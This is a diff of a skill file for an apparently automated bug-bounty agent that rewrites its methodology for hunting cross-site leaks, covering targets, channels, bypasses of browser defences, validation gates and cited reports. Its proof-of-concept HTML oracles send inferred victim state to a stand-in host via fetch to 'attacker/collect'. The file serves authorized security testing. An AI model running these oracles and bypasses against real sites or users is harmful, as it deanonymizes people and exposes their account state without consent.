@@ -104,139 +104,207 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 
 ## Skill Methodology (Inlined)
 
-# HUNT-XS-LEAK — Cross-Site Leaks / Side-Channel State Disclosure
-
 ## Crown Jewel Targets
 
-XS-Leaks are sub-High alone but escalate to High/Critical when they confirm an attacker-chosen condition about a victim's account (email exists, account is admin, session is logged in) that a separate attack consumes.
+XS-Leaks (Cross-Site Information Leaks) is a browser-side vulnerability class where a malicious page observes *side effects* of cross-origin requests that the browser allows but does not fully hide — the attacker never reads the response body, they infer secret bits from *which* signals fire. Core principle: **two states of a target (logged-in vs logged-out, owner vs not) must produce a behaviorally distinguishable response**, and the browser must expose that difference through an observation channel. State is the asset: these answer yes/no questions about a victim's state. Deployment answer is almost always **No** to one or more of: `COOP`, `COEP`, `CORP`, `SameSite`, `X-Frame-Options`/`frame-ancestors`, `CSP`, Fetch Metadata. Absence of these is the exploitable configuration. Ranked by impact:
 
-- **Login/logout detection endpoints** — cross-origin fetch of a "logged in" page with a detectable success/failure difference
-- **User existence endpoints** — signup/login pages whose response differs by username (status, size, redirect)
-- **Private-by-state resources** — images/PDFs that 200 for the owner, 403/redirect for others
-- **Search endpoints** — cross-origin queries whose results length differs by search term
-- **Message/notification endpoints** — presence of a specific chat/message id detectable via window length
-- **CSP-protected sites** — CSP violation reports as a universal oracle when the site allows `report-uri`
+1. **Stateful GET endpoints that change status by session** — `GET /api/me`, `/api/session`, `/api/user/<id>` → 200 vs 401/403/404. Account enumeration, spear-phishing primed.
+2. **Search endpoints with per-state filtering** — `GET /search?q=<term>` → different result-set size per state; leakable via window.length / message length / timing.
+3. **Profile / resource pages private in one state** — private messages, orders, invoices, DMs, hidden profile tabs → 2xx (own/owner) vs 4xx (other) → owner deanonymization (Imgur #723175).
+4. **Dynamically generated JS endpoints that embed user state** — `__INITIAL_STATE__`, `config.js`, user object in script — leaks state AND is consumed cross-origin by script/iframe without CORS (X #2244229).
+5. **Image/CDN URLs with cookie-auth** (authenticated images, avatars) — image loads authenticate with cookies → onload/onerror oracle per state (Twitter LeakyImages #329957).
+6. **Error pages that echo/reflect request state** — `<object data="https://t/error-page?user=<guess>">` error events leak 2xx-vs-4xx → account existence (Twitter #505424, #92716).
+7. **Redirect chains to login / to the "next" page** — `window.open` + `window.name`/`window.length` leaks what the redirect resolved to (login vs logged-in landing) (Coinbase #160498).
+8. **Admin/role-gated resources** — privilege mapping and privilege-escalation chaining.
+9. **CSRF/one-time-token presence** — turned directly into CSRF/first-party write.
 
 ## Attack Surface Signals
 
-```
-Target page loads cross-origin URLs in <script>, <img>, <iframe>, <link>, fetch()
-Response differs by auth state / resource existence (200 vs 404 vs redirect)
-No COOP: cross-origin-isolation header
-No COEP: cross-origin-embedder-policy
-CORB/ORB present? (Blocks JSON/HTML cross-origin reads → forces side-channel)
-CSP with report-uri / report-to → violation-report oracle
-window.name / postMessage surface (state transfer oracle)
-```
+- Response to `/api/*`, `/user/*`, `/profile/*` differs by auth state — already known; now turn it into a *browser* observable.
+- Headers missing from the protected surface:
+  - `Cross-Origin-Opener-Policy: same-origin` (COOP) missing.
+  - `Cross-Origin-Resource-Policy` (CORP) missing → resource can be loaded cross-origin and *read* via timing/events.
+  - `Cross-Origin-Embedder-Policy` (COEP) missing.
+  - `Set-Cookie: ...; SameSite=None` (or missing SameSite) → cookies ride cross-site subresource requests and top-level navigations.
+  - `X-Frame-Options`/CSP `frame-ancestors` missing → iframable → frame counting/window.length leaks.
+  - No `Content-Security-Policy` → a CSP violation-report endpoint doubles as a leak channel.
+- `Cache-Control` on authenticated GETs → cache oracle for cross-user discrimination.
+- Any endpoint emitting `securitypolicyviolation`, using `window.name`, `performance.getEntries()`, or event-driven `onerror` behavior on error pages.
+- Tech stack note: Chrome 87+ hardened `window.length`, but classic channels still live: error events, MediaError, timing, cache, redirect chains.
 
 ## Step-by-Step Hunting Methodology
 
-1. **Pick an oracle.** Find a URL whose cross-origin response differs observably by a boolean condition you want to learn (logged in? user exists? message id valid? file present?).
-
-2. **Probe response-based signals first (cheapest):**
-   - `<img src=... onload onerror>` → 200 vs 404/403
-   - `<script src=...>` → error event when the body fails to parse (JSON/HTML as script)
-   - `<iframe src=...>` → `window.length` increments on load, `onload` fires
-   - `<form action=...>` submit → 302 vs 200 distinguishable via redirect target fetch
-
-3. **Probe browser state signals:**
-   - `history.length` before/after navigating iframe to a URL — dedup if previously visited
-   - `window.length` — frame count oracle (single-iframe, image-per-chunk pagination)
-   - Error/load events on `<object>`, `<embed>`, `<link rel=preload>`
-
-4. **Probe timing signals (when CORB/ORB blocks content):**
-   - `performance.now()` around fetch of large vs small blocked responses
-   - `performance.getEntriesByType('resource')` — resource timing reveals redirect chains
-   - SharedArrayBuffer + WebAssembly timing when cross-origin-isolated
-
-5. **Probe CSP-violation-report oracle:**
-   - Find a CSP that permits `report-uri`/`report-to` AND some origin for `img-src`/`script-src`
-   - Load victim URL with a payload that triggers a violation → report POST contains `blocked-uri`
-   - Attacker's reporting endpoint receives different reports depending on whether the load succeeded (state-dependent)
-
-6. **Probe COOP/COEP side effects:**
-   - Victim page with `Cross-Origin-Opener-Policy: same-origin` → `window.opener` becomes null and `window.name` transfer is cut → detectable state change
-   - This is itself a leak: COOP presence + window.name retention = cross-origin state read
-
-7. **Chain the leak:** the confirmed condition (account exists / is admin / has message) becomes input to a higher-impact attack (phishing targeting, ATO precondition, IDOR targeting).
+1. **Define the two (or N) states.** Pick a concrete discriminator: logged-in, admin, account-owner, content-exists.
+2. **Map the state-to-response delta with Burp.** For each candidate endpoint, record status code, body size, timing, and headers in each state. The delta MUST be non-empty for a leak to exist.
+3. **Establish a browser baseline.** `collect_baseline()` so attack responses can be diffed against normal traffic.
+4. **Choose the observation channel** that matches the response delta and the target's header posture (see Payload & Detection Patterns).
+5. **Build the PoC page.** A single HTML page hosted on an attacker origin — a local server or `data:` URL is insufficient; must be a real origin.
+6. **Run in a real browser.** Load the PoC in the victim state and in the other state; confirm the oracle flips. **This is mandatory** — status codes in Burp are not proof of a browser leak.
+7. **Reproduce** (≥3 consecutive runs) and re-test after a state change.
+8. **Validate with `validate_poc()`**, capture screenshots, then `mark_browser_verified()` before logging as `confirmed`.
+9. **Chain.** Leaks feed CSRF, account-takeover, IDOR, or user-enumeration queues. `find_chains()`.
 
 ## Payload & Detection Patterns
 
+Channels, the exact browser signal, and what leaks:
+
+| Channel | Signal | Leaks | Detection condition |
+|---|---|---|---|
+| Image load oracle | `img.onload` vs `onerror` | 2xx vs 4xx per state | state-dependent event fires |
+| Script/object/embed error events | `script.onerror`, `object` fallback, `embed` | request outcome | error fires in one state only |
+| Frame count | `window.length` (iframe count) | page exists vs error page | count differs |
+| window.name | persists across cross-origin navigations via `window.open` | final URL of redirect chain | value differs per state |
+| Resource timing | `performance.getEntriesByType('resource')` | request duration → result-set size | measurable delta |
+| Connection-pool / "boom" trick | parallel requests to unused origins | request count/outcome | downstream requests succeed/fail |
+| CSP violation reports | `securitypolicyviolation` + `report-uri`/`report-to` | frame/script acceptance | violation fires in one state |
+| MediaError code | `video.error.message` | user agent internal state | message differs |
+| Cache oracle | repeat-load timing | cached authenticated responses | fast load in one state only |
+| `history.length`/`window.closed` | popup open/close | redirect behavior | flips with state |
+| Focus/`document.hasFocus()` | popup focus | iframe/page landed | differs by state |
+| ETag-length oracle | `If-None-Match` + error-page body length | 2xx/4xx discrimination | length differs |
+
+Minimal proof skeletons:
+
 ```html
-<!-- Image oracle: existence detection -->
-<img src="https://target.com/private/file?id=123" onload="hit('exists')" onerror="hit('no')">
-
-<!-- Frame-count oracle: enumerate matching pages -->
-<iframe src="https://target.com/search?q=secret#1"></iframe>
+<!-- oracle: image-load state discrimination -->
 <script>
-  if (window.length === 2) fetch('//attacker/?match');  // 1 iframe + this doc
+const probe = (u) => {
+  const img = new Image();
+  img.onload = () => fetch('https://attacker/collect?u=' + encodeURIComponent(u) + '&state=load');
+  img.onerror = () => fetch('https://attacker/collect?u=' + encodeURIComponent(u) + '&state=error');
+  img.src = u;
+};
+probe('https://target/api/user/42/avatar');      // one state
+probe('https://target/api/user/999999/avatar');  // other state
 </script>
+```
 
-<!-- history.length dedup oracle -->
-<a id=probe href="https://target.com/visited-resource"></a>
-<script>probe.click(); if (history.length === N) leak('visited');</script>
+```html
+<!-- window.length frame-count oracle -->
+<iframe name="leak" src="https://target/profile/42"></iframe>
+<script>
+setTimeout(() => fetch('https://attacker/collect?len=' + window.length), 1500);
+</script>
+```
 
-<!-- CSP violation report oracle -->
-<img src="https://target.com/stateful-resource" onerror="...">
-<!-- CSP will not report if the resource loaded; reports blocked-uri to attacker when blocked -->
-
-<!-- Resource timing redirect chain -->
-<script>performance.getEntriesByType('resource').forEach(r => fetch('//attacker/?d='+r.duration));</script>
-
-<!-- window.name preservation (COOP-free) -->
-<!-- page1 sets window.name='secret'; cross-origin nav to target; back nav; read window.name -->
+```html
+<!-- script error-event oracle (account existence / owner deanonymization) -->
+<script>
+function s(u) { var e = document.createElement('script'); e.src = u;
+  e.onload = () => fetch('https://attacker/collect?ok=1&u=' + u);
+  e.onerror = () => fetch('https://attacker/collect?ok=0&u=' + u);
+  document.head.appendChild(e); }
+s('https://target/profile/42');   // 2xx → onload, 4xx → onerror
+</script>
 ```
 
 ## Common Root Causes
 
-1. **Missing `Cross-Origin-Resource-Policy` (CORP)** — allows cross-origin embedding of sensitive responses, enabling load/error oracles.
-2. **Missing `Cross-Origin-Opener-Policy` (COOP)** — allows window state (window.name, opener) to survive cross-origin navigation.
-3. **Missing `Cross-Origin-Embedder-Policy` (COEP)** — without it, `crossoriginIsolated` is false but side channels via SharedArrayBuffer are blocked only when COOP+COEP both set; partial configs leak timing.
-4. **Response code / length differs by auth or object existence** on a URL that can be embedded cross-origin (`Access-Control-Allow-Origin` or no `no-cors` blocker).
-5. **CSP misconfig with attacker-observable `report-uri`/`report-to`** on a page that embeds stateful resources.
-6. **Use of `window.open`/`location` redirects that retain `window.name`** without COOP — classic name-transfer leak.
+1. **No `SameSite` on session cookies** — `SameSite=None` (or legacy) lets cookies ride cross-site requests → image/script/iframe oracles work.
+2. **Missing `CORP`** (`Cross-Origin-Resource-Policy`) on stateful or authenticated resources — cross-origin pages can load and *probe* them.
+3. **Missing `COOP`** — attacker keeps a handle on a `window.open`ed target, enabling `window.name`/closed/timing leaks across the redirect chain.
+4. **Missing `X-Frame-Options`/CSP `frame-ancestors`** — resource is iframable → frame-counting and event oracles.
+5. **State-encoded status codes** — protected pages return 2xx for the owner/admin and 4xx for others (Imgur #723175).
+6. **User state embedded in JS/JSON blobs served cross-origin** — the `__INITIAL_STATE__`/dynamically-generated-JS pattern (X #2244229).
+7. **Error pages that vary with the request** — per-resource error bodies create an ETag-length/event oracle (Twitter #92716, #505424).
+8. **Authenticated caches** — `Cache-Control` on authed GETs → cache oracle.
+9. **`window.name` persistence** — any app forwarding `window.name` across navigation turns it into a state carrier.
+10. **No CSP at all** on attacker-influenceable output — CSP violation reports become a side channel, and CSP absence enables the JS channels.
 
 ## Bypass Techniques
 
-| Defense | Bypass |
-|---------|--------|
-| `X-Frame-Options: DENY` blocks iframes | Use `<img>`, `<script>`, `<link>`, `<object>`, fetch() oracles instead of iframes |
-| CORB/ORB blocks JSON/HTML reads | Switch to timing side channel, error events, or CSP violation reports |
-| SameSite cookies stop credentialed iframes | Drive the victim's browser directly (phishing) or use top-level navigation which sends cookies |
-| COOP blocks window.name | Use history.length, resource timing, or frame-count oracles (all unaffected by COOP) |
-| No `Access-Control-Allow-Origin` | Side channels don't need CORS — load-error, timing, and CSP-report oracles are CORS-free |
-| Cache headers differ per state | Abuse them as an oracle (cached vs not-cached via timing) |
-| XS-Leak detection in Chrome | Use IE/legacy-specific oracles (window.name, document.referrer) if the userbase includes them |
+Tested against common mitigations; try in this order:
+
+- **COOP missing → `window.open` top-level navigation.** Cross-site *top-level navigations* are exempt from `SameSite=Lax` for the destination's cookies. Use `window.open(url, 'x')` + poll `win.closed`/focus/timing.
+- **SameSite=Lax bypass via user-interaction / top-level GET.** Lax only blocks non-top-level cross-site subresources; a top-level GET to the protected page still carries cookies → window.length/event oracles on top-level iframes of *same-site* subdomains still work.
+- **Same-site cross-origin** (`victim.target.com` vs `other.target.com`): domain-scoped cookies may be shared → run the PoC from an attacker-held subdomain; frame-counting works (CVE-2022-22745).
+- **Redirect-chain leaks defeat CSP `frame-ancestors`/`XFO`.** A 3xx redirect from the protected page to an *unprotected* page still exposes the redirect's final location via `window.name`/`window.length`.
+- **COOP `same-origin` bypassed via popup-to-popup:** open two popups; the opener relationship between them survives even when the opener can't read the target — use the second popup as the oracle.
+- **CORP missing on subresources → timing.** Even when the document can't be framed, CORP-less subresources (scripts, images, fonts) are loadable and probeable → MediaError/error-event/timing channels (CVE-2022-34477).
+- **Event-message leak (CVE-2025-5266 / CVE-2025-5263):** `<script>` and `<link>` load/error events historically leaked cross-origin resource *existence*; browser fixes vary by version — test against older engine versions where these still fire.
+- **Frame counter (CVE-2020-16012, Chrome <87):** pre-87 Chrome exposed `window.length` for cross-origin iframes → page-existence oracle; relevant for clients on legacy engines.
+- **Cache oracle when `Cache-Control` missing on authed GET.**
+- **`window.name` persistence** across redirects — the value survives cross-origin navigation; look for app-controlled `window.name` forwards.
 
 ## Gate 0 Validation
 
-1. **What does the attacker learn?** A specific boolean about the victim's cross-origin state (logged in, user exists, resource present, admin flag). "I can tell when the page loads" is not enough — the condition must be attacker-chosen and meaningful.
-2. **Is the oracle reliable?** The signal must be reproducible across browsers/incognito, not a timing coincidence. Re-test 10x.
-3. **Is it automatable at scale?** Single-victim manual detection is Low; the report pays when the oracle can be scripted (e.g., CSV of usernames checked against a signup endpoint via a malicious page sent to one victim).
+A finding is NOT a confirmed XS-Leak until all of:
+
+- Two distinct target states established (logged-in vs out, owner vs not).
+- **Response delta proven** (status, body size, timing, or headers differ by state) — in Burp AND in browser.
+- **Browser-based validation performed.** Load the PoC in a real browser (Playwright/Chrome) in each state. A Burp-only 2xx-vs-4xx is *not* evidence of a leak.
+- Oracle flips deterministically across ≥3 runs.
+- PoC hosted on a real attacker origin (no `data:` URLs).
+- Screenshot evidence captured (`browser_screenshot`) and passed to `mark_browser_verified()` — required for `confirmed` confidence.
+- Reproducibility after state change.
+- Baseline collected (`collect_baseline`) for `validate_poc(baseline_id=)` diffing.
+
+Without the browser verification + screenshot artifact, cap confidence at `version_based`/`speculative` and mark the queue item `potential`, not `exploited`.
 
 ## Real Impact Examples
 
-**User enumeration / account-state leak:** A signup endpoint returns different status codes for existing vs new usernames. A page is loaded cross-origin with an `<img>` oracle per candidate — attacker learns which accounts exist. Chained with a credential-stuffing or targeted-phishing campaign → ATO at scale.
+1. **Twitter — user ID deanonymization via error-based side channel (#505424, terjanq).** A cross-origin page recovered a victim's numeric Twitter ID purely from *which* request errors fired for guessed IDs. The reporter was later responsible for a class of browser-side leak fixes.
+2. **X/Twitter — cross-domain leakage of Username/UserID via dynamically generated JS (#2244229).** A cookie-authenticated JS file embedded the user object (`self.__INITIAL_STATE__ = {"userId":"..."}`); cross-origin script/event oracles recovered it.
+3. **Twitter — LeakyImages (#329957).** Authenticated image endpoints were loadable cross-site AND reflected auth state → third-party sites could track whether a visitor was a logged-in Twitter user. Medium (CVSS 6.5).
+4. **Imgur — cross-site information leakage / account-owner deanonymization (#723175).** Protected resources returned 2xx for the owner and 4xx otherwise; an attacker page used script-tag load/error events to determine whether a victim owns a given profile → deanonymization.
+5. **Twitter — private-program access disclosure (#92716).** Logged-in vs logged-out responses to private-program URLs were distinguishable cross-site → leaked which programs a user has access to. Informative.
+6. **Coinbase — `window.opener` leak on Safari (#160498).** External links without `rel="noopener"` let the landing page retain a handle → fixed by adding `rel="noreferrer noopener"`.
+7. **Brave — persistent user tracking via `window.caches` (#1668815).** Cache API left browser-global state that survived Brave Shields → a cross-site persistent tracker.
+8. **Browser-level channels (CVE-2020-16012, CVE-2022-22745, CVE-2022-34477, CVE-2025-5263/5266, Chrome 151 series).** Each is an upstream fix to a leak channel; an engagement that finds one of these *still* firing on the deployed engine is immediately High/Critical.
 
-**Message/appointment existence leak (paying):** A booking site lets you fetch `/appointments/{uuid}`. Loading it cross-origin in an `<img>` (200 vs 403) tells the attacker whether a victim's specific appointment exists — combined with a known appointment UUID (leaked in a shared calendar invite), this reveals the victim's schedule.
+## Disclosed Report Citations
 
-## Related Skills & Chains
+Verified via HackerOne disclosed pages, the HackerOne disclosed-reports archive, NVD, Mozilla Security Advisories, and the Chrome Releases blog. ID-only, no URLs/bounties/years:
 
-- **`hunt-dom`** — window.name / postMessage state-transfer oracles overlap with DOM side-channel testing; combine when the target uses postMessage.
-- **`hunt-cors`** — if the endpoint DOES allow credentialed cross-origin reads, CORS is the direct leak and XS-Leak is unnecessary.
-- **`hunt-ato`** — an account-existence XS-Leak is the reconnaissance primitive for a credential-stuffing or OAuth-callback ATO campaign.
-- **`triage-validation`** — before claiming High, prove the oracle is reliable and automatable; a fragile single-browser signal is Low.
+- **#505424** — Twitter — Twitter ID exposure via error-based side-channel attack. Resolved.
+- **#2244229** — X/xAI — Cross-Domain Leakage of X Username/UserID due to Dynamically Generated JS File. Resolved.
+- **#329957** — X/xAI — Tracking of users via Twitter cookie auth flaw on image requests. Medium (CVSS 6.5). Resolved.
+- **#723175** — Imgur — De-anonymization Attack: Cross Site Information Leakage. Resolved.
+- **#92716** — Twitter — Private Programs users disclosure and de-anonymous-ize. Informative.
+- **#160498** — Coinbase — window.opener leaking to external domains upon redirect on Safari. Resolved.
+- **#1668815** — Brave — Persistent user tracking using window.caches (bypassing Brave Shields). Resolved.
+
+Verified CVEs (NVD + vendor advisories):
+
+- **CVE-2020-16012** — Chrome <87 (graphics) — Side-channel info leak via crafted HTML page (Chrome severity Low). Reporter: Aleksejs Popovs.
+- **CVE-2022-22745** — Firefox <96 / ESR<91.5 — `securitypolicyviolation` via `frame-ancestors`, CWE-203. Reporter: Jannis Rautenstrauch.
+- **CVE-2022-34477** — Firefox <102 — MediaError message leak (same-site cross-origin), CWE-203. Reporter: Jannis Rautenstrauch.
+- **CVE-2025-5263** — Firefox <139 — Script error-handling isolation → cross-origin leak, CWE-200 (CISA-ADP). Reporter: terjanq.
+- **CVE-2025-5266** — Firefox <139 — Script/link load-error events leak cross-origin resource state, CWE-200 (CISA-ADP).
+- **CVE-2026-17696** — Chrome 151 Media — Media device info leak, CWE-1300 (Chromium High).
+- **CVE-2026-17760** — Chrome 151 NoStatePrefetch — Prefetch info leak, CWE-1300 (Chromium High).
+- **CVE-2026-17800** — Chrome 151 MediaRecording — Media recording info leak, CWE-1300 (Chromium High).
+- **CVE-2026-17907** — Chrome 151 Network — Network info leak, CWE-1300 (Chromium High).
+- **CVE-2026-18019** — Chrome 151 Media — Media info leak, CWE-1300 (Chromium Low).
+
+Exclusion note: IDs/CVEs seen only in secondary blog posts without a verifiable primary page were NOT cited.
 
 ## Validation Subagent
 
 Before logging a finding, spawn a dedicated subagent to independently confirm exploitability:
 
-1. Pass all evidence (URL, oracle type, condition leaked, browser test) to the subagent.
-2. The subagent must independently reproduce the oracle in a clean browser profile — not just restate the hypothesis.
-3. If the leak depends on browser behavior, verify in at least two engines (Chromium + Firefox).
-4. Only after validation succeeds, capture evidence, assign severity, and log the finding.
+1. **All cited H1 IDs fetched and matched** to title, program, weakness, and disposition; all CVEs confirmed against NVD/vendor advisories with matching descriptions.
+2. **Two target states established** and the **response delta proven** (status, body size, timing, headers) in Burp AND in a real browser.
+3. **PoC origin is attacker-controlled** (not `data:`/`file:`); PoC replayed in victim state and non-victim state.
+4. **Oracle flips deterministically** across ≥3 runs; re-tested after a state change.
+5. **Screenshot captured in each state** (`browser_screenshot`); **`mark_browser_verified()` called** with the screenshot path — required for `confirmed` confidence.
+6. **`validate_poc()` run** with `baseline_id` from `collect_baseline()`.
+7. **Mitigations accounted for**: no CSP/COOP/CORP/SameSite header silently neutralizes the channel; at least one bypass technique (top-level navigation, same-site subdomain, redirect chain, popup-to-popup, subresource timing, legacy-engine channels) attempted and documented before classifying `potential`.
+8. **Reproducibility**: identical oracle flip ≥3 runs; evidence (PoC page, request/response, browser screenshots) in the finding.
+9. **Classification honest**: `exploited` only with reproducible browser impact; `potential` if the channel is present but blocked after exhaustive bypass; `false_positive` if a mitigation (COOP/CORP/SameSite/frame-ancestors) withstood.
+10. **Severity calibrated**: state leak enabling deanonymization/admin mapping/CSRF-token recovery → High; login-state detection alone → Medium; tracking-only → Low; browser-engine-level channel still firing on deployed engine → High/Critical.
 
-This gate prevents false positives, hallucinated impact, and non-reproducible findings from entering the report.
+---
+
+## Related Skills & Chains
+
+- **`hunt-xs-leak` vs `hunt-dom`** — both are client-side browser bugs; XS-leaks are *cross-origin state inference* via side channels, DOM bugs are *same-origin execution*. The leak feeds the enumeration queue for both.
+- **`hunt-csrf`** — leaked CSRF/one-time token presence is directly exploitable as a first-party write primitive.
+- **`hunt-ato`** — account-existence/owner/role leaks are the enumeration layer of ATO chains (deanonymization → targeted phishing/reset).
+- **`hunt-idor`** — owner-vs-not status discrimination amplifies IDOR: a leak tells you *which* object ID belongs to the victim before you test access.
+- **`hunt-subdomain`** — a same-site attacker-held subdomain is the standard XS-Leak launch platform (CVE-2022-22745).
+- **`hunt-session`** — login-state leaks and cookie-attribute gaps (missing SameSite) are the leak's precondition.
+- **`triage-validation`** — apply the Gate 0 gate: no XS-Leak finding without browser-proven deterministic oracle flip + screenshot; a Burp-only 2xx-vs-4xx is not evidence.
 
 ---
 
